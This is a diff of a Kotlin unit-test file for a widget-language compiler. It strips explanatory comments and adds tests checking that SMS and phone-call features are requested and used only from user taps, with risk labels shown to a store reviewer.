         assertEquals("[[1, 2], [3, 4], [5]]", text("chunk([1, 2, 3, 4, 5], 2)", owl))
         assertEquals("[]", text("chunk([], 3)", owl))
-        // Fewer than one per row would never end: it takes one.
         assertEquals("[[1], [2]]", text("chunk([1, 2], 0)", owl))
         assertEquals("[[1, 2]]", text("chunk([1, 2], 5)", owl))
-        // Rows with their place, as a hand-built grid keys them.
         assertEquals("r0:a,b r1:c", text("join(chunk([\"a\", \"b\", \"c\"], 2).map((row, i) => \"r\" + i + \":\" + join(row, \",\")), \" \")", owl))
         assertTrue(compileError("widget {\n meta { owl: 10 }\n let r = chunk([1], 1)\n Text { text: 1 } }").contains("needs owl 11"))
     }
@@ -1147,7 +1239,6 @@ class LangTest {
         assertEquals("WhatsApp", text("join(rank(apps, \"work\").map(a => a.name), \",\")", apps))
         assertEquals("0", text("len(rank(apps, \" \"))", apps))
         assertEquals("Visual Studio Code", text("join(rank([\"Claude Code\", \"Visual Studio Code\"], \"vsc\"), \",\")", apps))
-        // Enter opens at initials or better, by name or alias, for one line of two words at most.
         val enter = listOf("Files" to "fi", "Visual Studio Code" to "vsc", "Files" to "il", "Visual Studio Code" to "vis stu code", "Visual Studio Code" to "vis\\ncode")
         assertEquals("true,true,false,false,false", enter.joinToString(",") { (n, q) -> text("strongMatch(\"$n\", \"$q\")", "meta { owl: 11 }") })
         assertEquals("true", text("strongMatch(apps[3], \"work\")", apps))
@@ -1168,21 +1259,18 @@ class LangTest {
         assertTrue(compileError("panel {\n meta { owl: 10 }\n Text { text: 1 } }").contains("needs owl 11"))
         assertTrue(compileError("panel {\n meta { owl: 11 }\n size: 2x2\n Text { text: 1 } }").contains("a panel only takes enter"))
         assertTrue(compileError("panel {\n meta { owl: 11 }\n onTap: close()\n Text { text: 1 } }").contains("only onSubmit"))
-        // Arrow and Tab keys from the bar: at the panel's top, never on a node.
         val keys = Compiler.compile("panel {\n meta { owl: 11 }\n state pick = 0\n onKey: pick = value == \"up\" ? pick + 1 : pick - 1\n Text { text: pick } }")
         assertNotNull(keys.onKey)
         assertTrue(compileError("panel {\n meta { owl: 11 }\n Text { text: 1; onKey: close() } }").contains("onKey goes at the top of a panel"))
         assertTrue(compileError("panel {\n meta { owl: 11 }\n screen { Text { text: 1 } } }").contains("a panel is a screen already"))
         assertTrue(compileError("app {\n meta { owl: 11 }\n Text { text: query } }").contains("only a panel has"))
         assertTrue(compileError("widget {\n meta { owl: 11 }\n Text { text: query } }").contains("only a panel has"))
-        // A panel's own state named query wins, as declarations shadow the tile's names.
         Compiler.compile("panel {\n meta { owl: 11 }\n state query = 1\n Text { text: query } }")
     }
 
     @Test fun aPanelSaysHowMuchItCoversHome() {
         assertNull(Compiler.compile("panel {\n meta { owl: 11 }\n Text { text: 1 } }").opacity)
         assertNotNull(Compiler.compile("panel {\n meta { owl: 13 }\n opacity: 0.9\n Text { text: 1 } }").opacity)
-        // Worked out as it shows, like the rest of the panel.
         assertNotNull(Compiler.compile("panel {\n meta { owl: 13 }\n state dim = true\n opacity: dim ? 0.8 : 1\n Text { text: 1 } }").opacity)
         assertTrue(compileError("panel {\n meta { owl: 12 }\n opacity: 0.9\n Text { text: 1 } }").contains("needs owl 13"))
         for (bad in listOf("1.5", "-0.1", "\"half\"")) {
@@ -1222,7 +1310,6 @@ class LangTest {
         assertTrue(compileError("strip {\n meta { owl: 24 }\n Text { text: 1; onTap: close() } }").contains("the strip stays on home"))
         assertTrue(compileError("strip {\n meta { owl: 24 }\n}").contains("a strip needs at least one node"))
         assertTrue(compileError("strip {\n meta { owl: 24 }\n Browser { url: \"https://example.com\" } }").contains("or the strip"))
-        // android.strip and a Row that scrolls are owl 24 wherever they're used.
         assertTrue(compileError("widget {\n meta { owl: 23 }\n source s = android.strip\n Text { text: 1 } }").contains("needs owl 24"))
         assertTrue(compileError("widget {\n meta { owl: 23 }\n Row { scroll: true; Text { text: 1 } } }").contains("needs owl 24"))
         Compiler.compile("widget {\n meta { owl: 24 }\n Row { scroll: true; Text { text: 1 } } }")
@@ -1245,7 +1332,6 @@ class LangTest {
         val host = TestHost(p)
         val env = Env.root(host)
         val row = (p.screen!!.single() as WNode.Element).children.map { it as WNode.Element }
-        // The press, then a repeat: the state is set once, the key sent each time.
         row[0].handlers["onPress"]!!.run(env, listOf(Num(0.0), Num(0.0), Num(0.0)))
         row[0].handlers["onPress"]!!.run(env, listOf(Num(0.0), Num(0.0), Num(1.0)))
         assertEquals(Str("up"), host.slots[1])
@@ -1265,7 +1351,6 @@ class LangTest {
         assertTrue(compileError("keybar {\n meta { owl: 12 }\n Text { text: 1; onTap: latch(\"ctrl\", \"twice\") } }").contains("once, locked, off"))
         assertEquals(Lst(listOf(Str("a"))), Compiler.compile("keybar {\n meta { owl: 12 }\n Text { text: keys({a: 1}) } }").let { (it.screen!![0] as WNode.Element).props["text"]!!(Env.root(TestHost(it))) })
         assertTrue(compileError("widget {\n meta { owl: 12 }\n Text { text: typeText(1) } }").contains("is an action"))
-        // Anywhere in owl 12, not only in extra keys.
         for (old in listOf("Text { text: 1; onTap: pressKey(\"esc\") }", "Text { text: 1; onPress: haptic() }", "Text { text: 1; onRelease: haptic() }")) {
             assertTrue(compileError("widget {\n meta { owl: 11 }\n $old }").contains("needs owl 12"))
             Compiler.compile("widget {\n meta { owl: 12 }\n $old }")
@@ -1283,7 +1368,6 @@ class LangTest {
         for (h in listOf("onPress", "onRelease")) {
             assertTrue(compileError("keybar {\n meta { owl: 15 }\n Box { $h: pickImages(); Text { text: 1 } } }").contains("put it in onTap"))
         }
-        // A handler inside another node's doesn't carry over: the outer one is onTap again after it.
         Compiler.compile("keybar {\n meta { owl: 15 }\n Box { onPress: haptic(); onTap: pickImages(); Text { text: 1 } } }")
     }
 
@@ -1297,15 +1381,12 @@ class LangTest {
         assertEquals(listOf("speech toggle"), host.actions)
         assertTrue(compileError(src.replace("owl: 15", "owl: 14")).contains("needs owl 15"))
         assertTrue(compileError(src.replace("\"toggle\"", "\"listen\"")).contains("speech takes start, stop, toggle, cancel"))
-        // Nothing comes back from it: what's heard is the source's.
         assertTrue(compileError(src.replace("text: said.text", "text: speech(\"start\")")).contains("gives nothing back"))
         assertTrue(compileError("widget {\n meta { owl: 15 }\n Text { text: 1; onTap: speech(\"start\") } }").contains("source said = android.speech"))
-        // Starting may ask for the microphone: from a tap, not a press or a trigger. Stopping from anywhere.
         for (h in listOf("onPress", "onRelease")) assertTrue(compileError(src.replace("onTap", h)).contains("start it in onTap"))
         Compiler.compile(src.replace("onTap: speech(\"toggle\")", "onTap: speech(\"start\"); onRelease: speech(\"stop\")"))
         assertTrue(compileError(src.replace("typeText(value)", "speech(\"start\")")).contains("not in a trigger"))
         Compiler.compile(src.replace("typeText(value)", "speech(\"stop\")"))
-        // Only on said.final may type what was heard: not said.text, though it ends with the same words.
         assertTrue(p.triggers.single().dictation)
         assertFalse(Compiler.compile(src.replace("on said.final", "on said.text")).triggers.single().dictation)
         val other = "widget {\n meta { owl: 15 }\n source said = android.speech\n state final = \"\"\n on final { typeText(value) }\n Text { text: said.text; onTap: speech(\"toggle\") } }"
@@ -1323,13 +1404,10 @@ class LangTest {
         assertTrue(compileError(src.replace("owl: 18", "owl: 17")).contains("needs owl 18"))
         assertTrue(compileError(src.replace("\"request\"", "\"open\"")).contains("location takes request"))
         assertTrue(compileError(src.replace("onTap: location", "text: location")).isNotEmpty())
-        // The permission dialog only for a tap: not as the finger goes down, not on a timer or a fetched value.
         for (h in listOf("onPress", "onRelease")) assertTrue(compileError(src.replace("onTap", h)).contains("put it in onTap"))
         assertTrue(compileError(src.replace(" Text {", " every 1m { location(\"request\") }\n Text {")).contains("not in a trigger"))
         assertTrue(compileError("widget {\n meta { owl: 18 }\n Text { text: \"where?\"; onTap: location(\"request\") } }").contains("declare it"))
-        // A widget's own name for something else still compiles.
         Compiler.compile("widget {\n meta { owl: 18 }\n let location = \"home\"\n Text { text: location } }")
-        // The store's reviewer sees it flagged.
         assertEquals(listOf("knows roughly where the phone is; check where it sends that"), Review.risks(p.commands).map { it.removePrefix("command ").substringBefore(": ") })
     }
 
@@ -1355,7 +1433,6 @@ class LangTest {
         val p = Compiler.compile(src)
         assertEquals(TriggerKind.FRAME, p.triggers.single().kind)
         assertEquals(listOf("dt"), p.triggers.single().action.params)
-        // The frame clock runs it, which only an animated widget has.
         assertTrue(p.animated)
         assertTrue(compileError(src.replace("owl: 21", "owl: 20")).contains("every frame needs owl 21"))
     }
@@ -1370,7 +1447,6 @@ class LangTest {
         assertEquals(listOf("calendar request"), host.actions)
         assertTrue(compileError(src.replace("owl: 18", "owl: 17")).contains("needs owl 18"))
         assertTrue(compileError(src.replace("\"request\"", "\"close\"")).contains("calendar takes request or open"))
-        // Opening needs no permission, and works with an event or without, on today.
         val open = Compiler.compile(src.replace("calendar(\"request\")", "calendar(\"open\", agenda.events[0])"))
         val openHost = TestHost(open)
         (open.root.single() as WNode.Element).handlers["onTap"]!!.run(Env.root(openHost), listOf(Num(0.0), Num(0.0)))
@@ -1384,6 +1460,65 @@ class LangTest {
         assertEquals(listOf("sees calendar event titles, times and locations; check nothing sends them elsewhere"), Review.risks(p.commands).map { it.removePrefix("command ").substringBefore(": ") })
     }
 
+    @Test fun androidSmsAskedForOnATapAndSentOnlyByTheUser() {
+        val src = "widget {\n meta { owl: 29 }\n source m = android.sms\n state to = \"\"\n Column { if !m.granted { Text { text: \"allow\"; onTap: sms(\"request\") } }\n Input { placeholder: \"text\"; onSubmit: sms(\"send\", to, value) }\n for t in m.threads key t.id { Text { text: t.name; onTap: to = t.address } } } }"
+        val p = Compiler.compile(src)
+        assertEquals("android.sms", (p.globals.single { it is Global.Source } as Global.Source).kind)
+        assertEquals(listOf("read your text messages, once you allow it", "send text messages when you tap"), p.commands)
+        assertEquals(
+            listOf("sees your text messages, login codes too; check nothing sends them elsewhere", "sends text messages as you, which can cost money; check which numbers it texts and what it says"),
+            Review.risks(p.commands).map { it.removePrefix("command ").substringBefore(": ") },
+        )
+        assertTrue(compileError(src.replace("owl: 29", "owl: 28")).contains("needs owl 29"))
+        assertTrue(compileError(src.replace("\"request\"", "\"read\"")).contains("sms takes request, send or open"))
+        assertTrue(compileError(src.replace("sms(\"send\", to, value)", "sms(\"send\", to)")).contains("sms(\"send\", number, text)"))
+        Compiler.compile(src.replace("onTap: to = t.address", "onTap: sms(\"send\", t, \"on my way\")"))
+        assertTrue(compileError(src.replace("onTap: to = t.address", "onPress: sms(\"send\", t, \"hi\")")).contains("put it in onTap"))
+        assertTrue(compileError(src.replace(" Column {", " every 1m { sms(\"send\", \"123\", \"hi\") }\n Column {")).contains("not in a trigger"))
+        assertTrue(compileError(src.replace(" Column {", " every 1m { sms(\"request\") }\n Column {")).contains("not in a trigger"))
+        assertTrue(compileError(src.replace(" Column {", " Browser { url: \"https://x.test\"; onTitle: sms(\"send\", \"123\", value) }\n Column {")).contains("works only in onTap, onLongPress or an Input's onSubmit"))
+        val open = Compiler.compile(src.replace("sms(\"send\", to, value)", "sms(\"open\", to)"))
+        assertEquals(listOf("read your text messages, once you allow it"), open.commands)
+        val computed = Compiler.compile(src.replace(" state to = \"\"\n", " state to = \"\"\n state w = \"open\"\n").replace("sms(\"send\", to, value)", "sms(w, to, value)"))
+        assertTrue(computed.commands.contains("send text messages when you tap"))
+    }
+
+    @Test fun androidCallsAskedForOnATapAndCalledOnlyFromOne() {
+        val src = "app \"phone\" {\n meta { owl: 29 }\n source c = android.calls\n Column { if !c.granted { Text { text: \"allow\"; onTap: calls(\"request\") } }\n for e in c.calls key e.id { Text { text: e.name; onTap: calls(\"call\", e) } } } }"
+        val p = Compiler.compile(src)
+        assertEquals("android.calls", (p.globals.single() as Global.Source).kind)
+        assertEquals(listOf("read the phone's calls and contacts, once you allow it", "place phone calls when you tap"), p.commands)
+        assertTrue(compileError(src.replace("owl: 29", "owl: 28")).contains("needs owl 29"))
+        assertTrue(compileError(src.replace("\"request\"", "\"dial\"")).contains("calls takes request, call, open, contact, delete or undo"))
+        assertTrue(compileError(src.replace("calls(\"call\", e)", "calls(\"call\")")).contains("calls(\"call\", number)"))
+        assertTrue(compileError(src.replace("onTap: calls(\"call\"", "onPress: calls(\"call\"")).contains("put it in onTap"))
+        assertTrue(compileError(src.replace(" Column {", " every 1m { calls(\"call\", \"123\") }\n Column {")).contains("not in a trigger"))
+        assertTrue(compileError(src.replace(" Column {", " every 1m { calls(\"request\") }\n Column {")).contains("not in a trigger"))
+        assertTrue(compileError(src.replace(" source c = android.calls\n", "").replace("!c.granted", "true").replace("for e in c.calls", "for e in []")).contains("declare it"))
+        val open = Compiler.compile(src.replace("onTap: calls(\"call\", e)", "onTap: calls(\"open\", e); onLongPress: calls(\"contact\", e)"))
+        assertEquals(listOf("read the phone's calls and contacts, once you allow it"), open.commands)
+        assertEquals(
+            listOf("sees who you called and were called by, and your contacts; check nothing sends them elsewhere", "places phone calls as you; check which numbers it calls and when"),
+            Review.risks(p.commands).map { it.removePrefix("command ").substringBefore(": ") },
+        )
+        val swipe = src.replace("onTap: calls(\"call\", e)", "drag: horizontal; onDrag: haptic(); onDragEnd: calls(\"delete\", e); onTap: calls(\"undo\")")
+        val deletes = Compiler.compile(swipe)
+        assertEquals(listOf("read the phone's calls and contacts, once you allow it", "delete calls from the call log when you swipe or tap"), deletes.commands)
+        assertTrue(Review.risks(deletes.commands).any { it.contains("deletes calls from the phone's call log") })
+        assertTrue(compileError(src.replace(" Column {", " every 1m { calls(\"delete\", c.calls[0]) }\n Column {")).contains("not in a trigger"))
+        assertTrue(compileError(src.replace(" Column {", " when c.granted { calls(\"undo\") }\n Column {")).contains("not in a trigger"))
+        assertTrue(compileError(src.replace("calls(\"call\", e)", "calls(\"delete\")")).contains("calls(\"delete\", entry)"))
+        assertTrue(compileError(src.replace("onTap: calls(\"call\", e)", "onPress: calls(\"delete\", e)")).contains("put it in onTap or onDragEnd"))
+        val page = " Browser { url: \"https://x.test\"; onTitle: %s }\n Column {"
+        assertTrue(compileError(src.replace(" Column {", page.format("calls(\"call\", \"123\")"))).contains("works only in onTap or onLongPress"))
+        assertTrue(compileError(src.replace(" Column {", page.format("calls(\"delete\", c.calls[0])"))).contains("works only in a handler of a touch"))
+        assertTrue(compileError(src.replace(" Column {", page.format("calls(\"undo\")"))).contains("works only in a handler of a touch"))
+        assertTrue(compileError(src.replace(" Column {", page.format("calls(\"request\")"))).contains("starts keeping your calls, so it works only in onTap or onLongPress"))
+        Compiler.compile(src.replace("onTap: calls(\"call\", e)", "onLongPress: calls(\"call\", e); onPress: calls(\"undo\")"))
+        val computed = Compiler.compile(src.replace(" source c = android.calls\n", " source c = android.calls\n state w = \"open\"\n").replace("calls(\"call\", e)", "calls(w, e)"))
+        assertTrue(computed.commands.containsAll(listOf("place phone calls when you tap", "delete calls from the call log when you swipe or tap")))
+    }
+
     @Test fun bluetoothBatteryAskedForOnATap() {
         val src = "widget {\n meta { owl: 25 }\n source v = android.volume\n Text { text: v.output.battery != null ? \"${'$'}{v.output.name} · ${'$'}{v.output.battery}%\" : v.output.name; onTap: volume(\"request\") } }"
         val p = Compiler.compile(src)
@@ -1391,11 +1526,9 @@ class LangTest {
         (p.root.single() as WNode.Element).handlers["onTap"]!!.run(Env.root(host), listOf(Num(0.0), Num(0.0)))
         assertEquals(listOf("volume request"), host.actions)
         assertTrue(compileError(src.replace("owl: 25", "owl: 24")).contains("owl 25"))
-        // The permission dialog only for a tap, and for a source that reads what it allows.
         for (h in listOf("onPress", "onRelease")) assertTrue(compileError(src.replace("onTap", h)).contains("put it in onTap"))
         assertTrue(compileError(src.replace(" Text {", " every 1m { volume(\"request\") }\n Text {")).contains("not in a trigger"))
         assertTrue(compileError("widget {\n meta { owl: 25 }\n Text { text: \"allow\"; onTap: volume(\"request\") } }").contains("x.output.granted"))
-        // The rest of volume(...) works anywhere, as before.
         Compiler.compile("widget {\n meta { owl: 12 }\n source v = android.volume\n every 1m { volume(\"up\") }\n Text { text: \"v\"; onPress: volume(50) } }")
     }
 
@@ -1407,13 +1540,10 @@ class LangTest {
         val host = TestHost(p)
         (p.root.single() as WNode.Element).handlers["onTap"]!!.run(Env.root(host), listOf(Num(0.0), Num(0.0)))
         assertEquals(listOf("airpods request"), host.actions)
-        // The permission dialog only for a tap: not as the finger goes down, not on a timer or a fetched value.
         for (h in listOf("onPress", "onRelease")) assertTrue(compileError(src.replace("onTap", h)).contains("put it in onTap"))
         assertTrue(compileError(src.replace(" Text {", " every 1m { airpods(\"request\") }\n Text {")).contains("not in a trigger"))
         assertTrue(compileError("widget {\n meta { owl: 18 }\n Text { text: \"allow\"; onTap: airpods(\"request\") } }").contains("declare it"))
-        // The rest switch the AirPods from anywhere, a trigger too: they never ask.
         Compiler.compile(src.replace(" Text {", " on a { airpods(\"anc\") }\n Text {").replace("onTap: airpods(\"request\")", "onPress: airpods(\"next\")"))
-        // airpods(...) alone, without the source, is listed too; and the store's reviewer sees it flagged.
         assertEquals(listOf(AIRPODS_COMMAND), Compiler.compile("widget {\n meta { owl: 18 }\n Text { text: \"anc\"; onTap: airpods(\"anc\") } }").commands)
         assertEquals(listOf("reads and changes the AirPods connected to the phone; check where it sends what it reads"), Review.risks(p.commands).map { it.removePrefix("command ").substringBefore(": ") })
     }
@@ -1428,7 +1558,6 @@ class LangTest {
         assertEquals(KeyNames.Combo(30, listOf(42)), KeyNames.combo("A"))
         assertEquals(KeyNames.Combo(110, listOf(42)), KeyNames.combo("shift+insert"))
         assertEquals(KeyNames.Combo(20, listOf(29, 56)), KeyNames.combo("ctrl+alt+t"))
-        // A shifted character holds Shift itself; + on its own, or last after a +, is the key.
         assertEquals(KeyNames.Combo(39, listOf(42)), KeyNames.combo(":"))
         assertEquals(KeyNames.Combo(13, listOf(29, 42)), KeyNames.combo("ctrl++"))
         assertEquals(KeyNames.Combo(13, listOf(42)), KeyNames.combo("+"))
@@ -1471,7 +1600,6 @@ class LangTest {
         assertFalse(Compiler.compile("app {\n meta { owl: 8 }\n Text { text: 1 } }").edge)
         assertTrue(compileError("app {\n meta { owl: 8 }\n state e = true\n edge: e\n Text { text: 1 } }").contains("edge is true or false"))
         assertTrue(compileError("widget {\n meta { owl: 8 }\n Text { text: 1 }\n screen { Text { text: screenInset } } }").contains("screenInset is for apps"))
-        // Not reserved: a widget's own screenInset still works.
         Compiler.compile("widget {\n let screenInset = 0\n Text { text: screenInset } }")
     }
 
@@ -1489,7 +1617,6 @@ class LangTest {
         assertTrue(compileError("face {\n meta { owl: 14 }\n state e = true\n edge: e\n Text { text: 1 } }").contains("edge is true or false"))
         assertTrue(compileError("face {\n meta { owl: 14 }\n Text { text: 1 }\n screen { Text { text: screenTop } } }").contains("screenTop is for apps"))
         Compiler.compile("face {\n meta { owl: 14 }\n edge: true\n Column { padding: [screenLeft, 0, screenRight, 0]\n Text { text: 1 } } }")
-        // Without edge a face starts below the status bar and beside a cutout, so there's nothing for them to measure.
         assertTrue(compileError("face {\n meta { owl: 14 }\n Spacer { width: screenLeft } }").contains("screenLeft is for faces with edge"))
         assertTrue(compileError("face {\n meta { owl: 14 }\n Spacer { height: screenTop } }").contains("screenTop is for apps"))
         assertTrue(compileError("face {\n meta { owl: 14 }\n edge: false\n Spacer { height: screenTop } }").contains("screenTop is for apps"))
@@ -1500,7 +1627,6 @@ class LangTest {
         Compiler.compile("face {\n meta { owl: 10 }\n Text { text: 1; onLongPress: close() }\n screen { Text { text: 2 } } }")
         Compiler.compile("app {\n meta { owl: 10 }\n state n = 0\n Text { text: n; onLongPress: n = x } }")
         Compiler.compile("widget {\n meta { owl: 10 }\n Text { text: 1; onTap: screen() }\n screen { Text { text: 2; onLongPress: close() } } }")
-        // A component can go anywhere: on a tile the launcher leaves its long presses to the home screen.
         Compiler.compile("widget {\n meta { owl: 10 }\n component Hold() { Text { text: 1; onLongPress: run(\"true\") } }\n Hold { } }")
         assertTrue(compileError("widget {\n meta { owl: 10 }\n Text { text: 1; onLongPress: run(\"true\") } }").contains("long-press on a tile belongs to the home screen"))
         assertTrue(compileError("app {\n meta { owl: 9 }\n Text { text: 1; onLongPress: close() } }").contains("onLongPress needs owl 10"))
@@ -1513,35 +1639,26 @@ class LangTest {
         assertTrue(face.isFace)
         assertNull(face.size)
         assertNull(face.statusBar)
-        // Left of page 1 unless it says: 0, then -1, -2, ... further left.
         assertEquals(0, face.page)
         assertEquals(-2, Compiler.compile("face {\n meta { owl: 10 }\n page: -2\n Text { text: 1 } }").page)
         assertEquals(3, Compiler.compile("face {\n meta { owl: 10 }\n page: 3\n Text { text: 1 } }").page)
         assertEquals(false, Compiler.compile("face {\n meta { owl: 10 }\n statusBar: false\n Text { text: 1 } }").statusBar?.const?.truthy)
-        // A tile can't go left of page 1.
         assertEquals(1, Compiler.compile("widget {\n size: 2x2\n page: 0\n Text { text: 1 } }").page)
-        // Nor so far out that the pages beside it wrap around Int.
         assertEquals(-1000, Compiler.compile("face {\n meta { owl: 10 }\n page: -2147483648\n Text { text: 1 } }").page)
         assertEquals(1000, Compiler.compile("widget {\n page: 2147483647\n Text { text: 1 } }").page)
-        // A bare / as the command compiles rather than throwing past the compile error.
         Compiler.compile("widget {\n source s = cmd(\"/\")\n Text { text: s } }")
         assertFalse(Compiler.compile("widget {\n Text { text: 1 } }").isFace)
 
         assertTrue(compileError("face {\n Text { text: 1 } }").contains("needs owl 10"))
         assertTrue(compileError("face {\n meta { owl: 10 }\n size: 2x2\n Text { text: 1 } }").contains("unknown face property 'size'"))
-        // Read as it changes: a face can hide the status bar for a while.
         assertNotNull(Compiler.compile("face {\n meta { owl: 10 }\n state s = true\n statusBar: !s\n Text { text: 1; onTap: s = !s } }").statusBar)
         assertTrue(compileError("widget {\n statusBar: false\n Text { text: 1 } }").contains("unknown widget property"))
-        // An app can hide it too, from owl 11.
         assertNotNull(Compiler.compile("app \"a\" {\n meta { owl: 11 }\n state s = true\n statusBar: !s\n Text { text: 1; onTap: s = !s } }").statusBar)
         assertTrue(compileError("app \"a\" {\n meta { owl: 10 }\n statusBar: false\n Text { text: 1 } }").contains("needs owl 11"))
         assertEquals(OwlKind.Face, OwlKind.of("// mine\nface \"x\" {"))
-        // A face runs under the navigation bar, like an edge app; its screen { } doesn't.
         Compiler.compile("face {\n meta { owl: 10 }\n Spacer { height: screenInset } }")
-        // Its components and lets too, which are compiled before the face's own nodes.
         Compiler.compile("face {\n meta { owl: 10 }\n let bottom = screenInset + 8\n component Foot() { Spacer { height: screenInset } }\n Column { Foot { }  Spacer { height: bottom } } }")
         assertTrue(compileError("face {\n meta { owl: 10 }\n Text { text: 1; onTap: screen() }\n screen { Text { text: screenInset } } }").contains("screenInset is for apps"))
-        // A face has a screen's room: more nodes than a tile.
         val many = (1..600).joinToString("\n") { "Text { text: $it }" }
         Compiler.compile("face {\n meta { owl: 10 }\n Column {\n$many\n } }")
         assertTrue(compileError("widget {\n Column {\n$many\n } }").contains("more than 500 nodes"))
@@ -1556,7 +1673,6 @@ class LangTest {
         Compiler.compile("face {\n meta { owl: 10 }\n Column { frost: 24; background: alpha(surface, 0.4) } }")
         assertTrue(compileError("widget {\n meta { owl: 9 }\n Column { frost: 24 } }").contains("frost needs owl 10"))
         assertTrue(compileError("widget {\n meta { owl: 9 }\n component Card() { Column { } }\n Card { frost: 24 } }").contains("frost needs owl 10"))
-        // A color background is as old as backgrounds.
         Compiler.compile("widget {\n Column { background: alpha(surface, 0.5) } }")
     }
 
@@ -1569,9 +1685,7 @@ class LangTest {
             )
         assertEquals(listOf("font GET https://x.test/fonts/Inter.ttf", "font GET https://y.test/a.ttf"), p.commands)
         assertTrue(!p.needsLinux)
-        // The words are as old as fonts, written as a word or as text.
         Compiler.compile("widget {\n Text { text: 1; font: serif }\n Text { text: 2; font: \"sans\" } }")
-        // So is one picked at run time, as store widgets from before owl 10 do.
         Compiler.compile("widget {\n meta { owl: 8 }\n state f = \"mono\" persist\n Text { text: 1; font: f }\n Text { text: 2; font: f == \"mono\" ? \"mono\" : \"sans\" } }")
         assertTrue(compileError("widget {\n meta { owl: 9 }\n Text { text: 1; font: true ? \"mono\" : \"https://x.test/a.ttf\" } }").contains("a font of its own needs owl 10"))
         assertTrue(compileError("widget {\n meta { owl: 9 }\n asset f = base64\"AAEAAA==\"\n Text { text: 1; font: f } }").contains("a font of its own needs owl 10"))
@@ -1595,7 +1709,6 @@ class LangTest {
         assertTrue(compileError("app {\n meta { owl: 8 }\n onTap: close()\n Text { text: 1 } }").contains("handlers go on the nodes"))
         assertTrue(compileError("app {\n meta { owl: 8 }\n back: true\n Text { text: 1 } }").contains("back and onBack go together"))
         assertTrue(compileError("app {\n meta { owl: 8 }\n onBack: close()\n Text { text: 1 } }").contains("back and onBack go together"))
-        // What an app's title, back and onBack use counts toward the level it must declare.
         assertTrue(compileError("app {\n meta { owl: 8 }\n title: capitalize(\"x\")\n Text { text: 1 } }").contains("needs owl 9"))
         assertTrue(compileError("app {\n meta { owl: 8 }\n back: true\n onBack: { if true { close() } }\n Text { text: 1 } }").contains("needs owl 9"))
         assertTrue(compileError("app {\n meta { owl: 8 }\n screen { Text { text: 1 } } }").contains("is a screen already"))
@@ -1612,13 +1725,10 @@ class LangTest {
         val svg = "<svg viewBox=\"0 0 48 48\"><circle cx=\"24\" cy=\"24\" r=\"20\" fill=\"currentColor\"/></svg>"
         val app = Compiler.compile("app \"x\" {\n meta { owl: 8 }\n title: \"X\"\n icon: \"\"\"\n  $svg\n \"\"\"\n Text { text: 1 } }")
         assertEquals(svg, app.icon)
-        // title still comes from title:, wherever icon: is
         assertEquals("X", app.screenTitle!!(Env.root(TestHost(app))).toString())
         assertEquals(null, Compiler.compile("app {\n meta { owl: 8 }\n Text { text: 1 } }").icon)
         assertTrue(compileError("app {\n meta { owl: 8 }\n icon: \"logo.png\"\n Text { text: 1 } }").contains("one <svg>"))
-        // Drawn before the app runs: no expressions.
         assertTrue(compileError("app {\n meta { owl: 8 }\n state c = \"red\"\n icon: \"<svg fill='${'$'}{c}'></svg>\"\n Text { text: 1 } }").contains("an SVG in a string"))
-        // Or an image embedded as an asset.
         val png = java.util.Base64.getEncoder().encodeToString(byteArrayOf(-119, 80, 78, 71))
         val withPng = Compiler.compile("app {\n meta { owl: 8 }\n asset logo = base64\"$png\"\n icon: logo\n Text { text: 1 } }")
         assertEquals(listOf(-119, 80, 78, 71), withPng.iconImage!!.map { it.toInt() })
@@ -1635,12 +1745,10 @@ class LangTest {
         assertTrue(compileError("widget {\n meta { owl: 4 }\n Text { text: 1; onTap: volume(\"loud\") } }").contains("volume takes"))
         assertTrue(compileError("widget {\n meta { owl: 4 }\n Text { text: 1; onTap: notification(\"read\", \"k\") } }").contains("notification takes"))
         assertTrue(compileError("widget {\n Text { text: 1; onTap: media(\"rewind\") } }").contains("media takes"))
-        // The words themselves, and a level in percent for volume, compile.
         Compiler.compile("widget {\n meta { owl: 7 }\n Text { text: 1; onTap: { media(\"next\"); volume(\"50\"); volume(\"mute\"); torch(\"on\"); notification(\"dismiss\", \"k\") } } }")
         assertTrue(compileError("widget {\n Text { text: 1; onTap: volume(50) } }").contains("volume needs owl 4"))
     }
 
-    /** Owl 13's phone controls: Android's panels, the other volume streams, and clearing, pressing and replying to notifications. */
     @Test fun phoneControlsOfOwl13() {
         val p =
             Compiler.compile(
@@ -1652,16 +1760,12 @@ class LangTest {
         val risks = Review.risks(p.commands)
         assertTrue(risks.any { it.contains("sends messages as you") })
         assertTrue(risks.any { it.contains("presses buttons on other apps' notifications") })
-        // Built while it runs, the text is what the reviewer can't see.
         val built = Compiler.compile("widget {\n meta { owl: 13 }\n state t = \"\"\n Input { onSubmit: notification(\"reply\", \"k\", value) } }")
         assertTrue(built.commands.contains("reply to notifications as you: text built from widget values"))
-        // Each is owl 13, even on actions that are older.
         for (call in listOf("settings(\"wifi\")", "volume(30, \"ring\")", "notification(\"clear\")", "notification(\"reply\", \"k\", \"hi\")")) {
             compileError("widget {\n meta { owl: 12 }\n Text { text: 1; onTap: $call } }").let { assertTrue(it, it.contains("needs owl 13")) }
         }
-        // A word not written out, with three values, is a word from owl 13 too.
         compileError("widget {\n meta { owl: 12 }\n state w = \"action\"\n Text { text: 1; onTap: notification(w, \"k\", 0) } }").let { assertTrue(it, it.contains("needs owl 13")) }
-        // Each word takes its own number of values.
         compileError("widget {\n meta { owl: 13 }\n Text { text: 1; onTap: notification(\"clear\", \"k\") } }").let { assertTrue(it, it.contains("notification(\"clear\")")) }
         compileError("widget {\n meta { owl: 13 }\n Text { text: 1; onTap: notification(\"reply\", \"k\") } }").let { assertTrue(it, it.contains("notification(\"reply\", key, text)")) }
         compileError("widget {\n meta { owl: 13 }\n Text { text: 1; onTap: notification(\"open\") } }").let { assertTrue(it, it.contains("notification(\"open\", key)")) }
@@ -1669,7 +1773,6 @@ class LangTest {
         assertTrue(compileError("widget {\n meta { owl: 13 }\n Text { text: 1; onTap: volume(30, \"call\") } }").contains("volume's stream is"))
     }
 
-    /** drag: picks the one direction onDrag follows, and onDragEnd says how fast the finger let go (owl 13). */
     @Test fun dragsAlongOneDirection() {
         Compiler.compile("widget {\n meta { owl: 13 }\n state x = 0\n Box { offset: [x, 0]; drag: horizontal; onDrag: x = x + dx; onDragEnd: { if abs(vx) > 1000 { x = 0 } } } }")
         compileError("widget {\n meta { owl: 12 }\n state x = 0\n Box { drag: horizontal; onDrag: x = x + dx } }").let { assertTrue(it, it.contains("drag needs owl 13")) }
@@ -1679,7 +1782,6 @@ class LangTest {
         compileError("widget {\n meta { owl: 13 }\n component C() { Box { } }\n C { drag: horizontal } }").let { assertTrue(it, it.contains("drag goes on the node inside C")) }
     }
 
